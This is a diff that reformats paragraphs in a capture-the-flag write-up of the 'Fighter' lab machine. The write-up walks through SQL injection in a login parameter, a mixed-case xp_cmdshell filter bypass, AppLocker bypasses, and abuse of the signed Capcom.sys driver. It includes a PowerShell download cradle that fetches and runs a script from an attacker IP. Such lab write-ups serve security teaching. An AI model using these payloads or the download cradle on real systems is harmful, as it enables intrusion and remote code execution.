@@ -50,7 +50,9 @@ A `feroxbuster` sweep of the members vhost, with `-x asp,aspx,html`, finds an `/
 
 ## 0x02 · the form that types for you
 
-The login posts three fields, and one of them is the tell: a `logintype` parameter carrying a number. Flip `logintype=2` to `logintype=1-- -` and the server's reaction changes from a 500 error to a 302 redirect. That swing, from "I crashed" to "I am happy," is the signature of SQL injection. The double-dash and trailing space comment out the rest of the query, and the database stops choking. Picture a clerk who reads your form aloud to the back office word for word. Most people write a name in the name box. You write a name, then a period, then a brand new sentence of instructions, and the clerk reads all of it to the office in the same flat voice. The office cannot hear your punctuation. It just follows along.
+The login posts three fields, and one of them is the tell: a `logintype` parameter carrying a number. Flip `logintype=2` to `logintype=1-- -` and the server's reaction changes from a 500 error to a 302 redirect. That swing, from "I crashed" to "I am happy," is the signature of SQL injection. The double-dash and trailing space comment out the rest of the query, and the database stops choking.
+
+Picture a clerk who reads your form aloud to the back office word for word. Most people write a name in the name box. You write a name, then a period, then a brand new sentence of instructions, and the clerk reads all of it to the office in the same flat voice. The office cannot hear your punctuation. It just follows along.
 
 From there it is a column-counting exercise. A `UNION SELECT 1,2,3,4,5,6-- -` proves a six-column result, and the value you plant in column five comes back to you in an `Email` cookie, which becomes your readout window. Through that window the database introduces itself.
 
@@ -63,7 +65,9 @@ logintype=1 UNION SELECT 1,2,3,4,@@version,6-- -   -> Microsoft SQL Server 2014
 
 ## 0x03 · the filter that only read lowercase
 
-MSSQL has a stored procedure called `xp_cmdshell` that runs whatever you give it as a Windows command. It is the most direct line from "I can query your database" to "I can run programs on your server." So of course something is watching for it. Type the name straight and a filter swats the request away. The filter, though, was written by someone who forgot that SQL keywords do not care about capitalization while their crude string match very much does. Spell it `xp_cmDshElL` and the filter, scanning for an exact lowercase string, sees nothing it recognizes while SQL Server understands it perfectly.
+MSSQL has a stored procedure called `xp_cmdshell` that runs whatever you give it as a Windows command. It is the most direct line from "I can query your database" to "I can run programs on your server." So of course something is watching for it. Type the name straight and a filter swats the request away.
+
+The filter, though, was written by someone who forgot that SQL keywords do not care about capitalization while their crude string match very much does. Spell it `xp_cmDshElL` and the filter, scanning for an exact lowercase string, sees nothing it recognizes while SQL Server understands it perfectly.
 
 Think of it like a bouncer with a list of banned names who only checks for them in all-lowercase handwriting. Write your banned name in a jumble of caps and he waves you through, because he was matching ink, not meaning. Prove the execution with a ping you can hear on your own wire.
 
@@ -81,7 +85,9 @@ Command execution is not a shell yet, and the first attempt to upgrade it hits a
 C:\Windows\SysWOW64\WindowsPowerShell\v1.0\powershell.exe
 ```
 
-Picture a club with a strict guest list at the main entrance, and a service door around the side that nobody bothered to add to the list. Same building, same dance floor, but the bouncer at the front was the only bouncer. AppLocker did not fail. It simply guarded the doors someone remembered to point it at, and `SysWOW64` was not one of them. There are other side doors on this box too, each a known allow-list bypass: `MSBuild.exe` compiling inline C# from an XML project file, an executable uploaded with no `.exe` extension to dodge a name filter, and the perennially writable, perennially whitelisted `C:\Windows\System32\spool\drivers\color\`. Any of them gets code running. Through the 32-bit shell, a download cradle pulls a script and runs it in memory.
+Picture a club with a strict guest list at the main entrance, and a service door around the side that nobody bothered to add to the list. Same building, same dance floor, but the bouncer at the front was the only bouncer. AppLocker did not fail. It simply guarded the doors someone remembered to point it at, and `SysWOW64` was not one of them.
+
+There are other side doors on this box too, each a known allow-list bypass: `MSBuild.exe` compiling inline C# from an XML project file, an executable uploaded with no `.exe` extension to dodge a name filter, and the perennially writable, perennially whitelisted `C:\Windows\System32\spool\drivers\color\`. Any of them gets code running. Through the 32-bit shell, a download cradle pulls a script and runs it in memory.
 
 ```
 C:\Windows\SysWOW64\WindowsPowerShell\v1.0\powershell.exe "iex(new-object net.webclient).downloadstring('http://10.10.14.4/iceberg.ps1')"
@@ -116,7 +122,9 @@ driverquery /v | findstr /iv "system32\\drivers"
 Capcom   Capcom.sys   Running   C:\Windows\Capcom.sys
 ```
 
-`Capcom.sys` is real, and its story is almost too on the nose for a box called Fighter. Capcom shipped this driver with Street Fighter V's anti-cheat. It was signed by a legitimate vendor, so Windows loads it without complaint, and it exposes a control interface (an IOCTL) that does something no driver should ever do: it takes a function pointer from user space and calls it with kernel privileges, after briefly switching off a CPU protection meant to stop exactly that. In other words, the driver volunteers to run your code in the kernel and asks for nothing in return.
+`Capcom.sys` is real, and its story is almost too on the nose for a box called Fighter. Capcom shipped this driver with Street Fighter V's anti-cheat.
+
+It was signed by a legitimate vendor, so Windows loads it without complaint, and it exposes a control interface (an IOCTL) that does something no driver should ever do: it takes a function pointer from user space and calls it with kernel privileges, after briefly switching off a CPU protection meant to stop exactly that. In other words, the driver volunteers to run your code in the kernel and asks for nothing in return.
 
 Think of it like a museum that hires an armored truck, gives the driver a master key to every vault, and then lets any visitor phone the truck and tell it where to go. The truck is bonded, insured, completely legitimate. That is the whole problem. Its credentials are real, so the guards wave it through while it does exactly what the caller on the phone says. A signed driver is a borrowed badge that the operating system never thinks to question.
 
@@ -142,9 +150,13 @@ The root flag has one last joke. It is locked inside a `root.exe` on the desktop
 
 ## 0x07 · the honest caveat
 
-It is easy to read Fighter as a museum of old mistakes, and the specific pieces are old. Nobody is shipping `Capcom.sys` in 2026, the patched SQL filter is trivial, and AppLocker has hardened since. But every link in this chain is a live bug class wearing a period costume. The SQL injection is the oldest confession there is, a program that could not tell your data from its instructions. The mixed-case `xp_cmDshElL` is every allow-list and deny-list that matches strings instead of meaning, defeated the moment an attacker changes the spelling without changing the sense. The 32-bit PowerShell and the color directory are AppLocker doing precisely what it was told, which was less than someone assumed. The world-writable `clean.bat` is a permission nobody re-read after they set it. None of these got fixed by a single patch, because none of them was really a missing patch.
+It is easy to read Fighter as a museum of old mistakes, and the specific pieces are old. Nobody is shipping `Capcom.sys` in 2026, the patched SQL filter is trivial, and AppLocker has hardened since. But every link in this chain is a live bug class wearing a period costume. The SQL injection is the oldest confession there is, a program that could not tell your data from its instructions.
 
-And the driver is the one that should keep an architect up at night, because it broke nothing and exploited nothing in the usual sense. The signature was valid. The load was permitted. The trust the operating system placed in a signed kernel driver was the entire vulnerability, and that same trust is the model that loads your graphics card driver and your antivirus right now. A bonded truck with a master key is wonderful until anyone can phone it. Code signing tells you who built a thing. It does not tell you the thing is safe, and Fighter is a long, patient demonstration of the gap between those two promises.
+The mixed-case `xp_cmDshElL` is every allow-list and deny-list that matches strings instead of meaning, defeated the moment an attacker changes the spelling without changing the sense. The 32-bit PowerShell and the color directory are AppLocker doing precisely what it was told, which was less than someone assumed. The world-writable `clean.bat` is a permission nobody re-read after they set it. None of these got fixed by a single patch, because none of them was really a missing patch.
+
+And the driver is the one that should keep an architect up at night, because it broke nothing and exploited nothing in the usual sense. The signature was valid. The load was permitted. The trust the operating system placed in a signed kernel driver was the entire vulnerability, and that same trust is the model that loads your graphics card driver and your antivirus right now.
+
+A bonded truck with a master key is wonderful until anyone can phone it. Code signing tells you who built a thing. It does not tell you the thing is safe, and Fighter is a long, patient demonstration of the gap between those two promises.
 
 ## 0x08 · outro
 
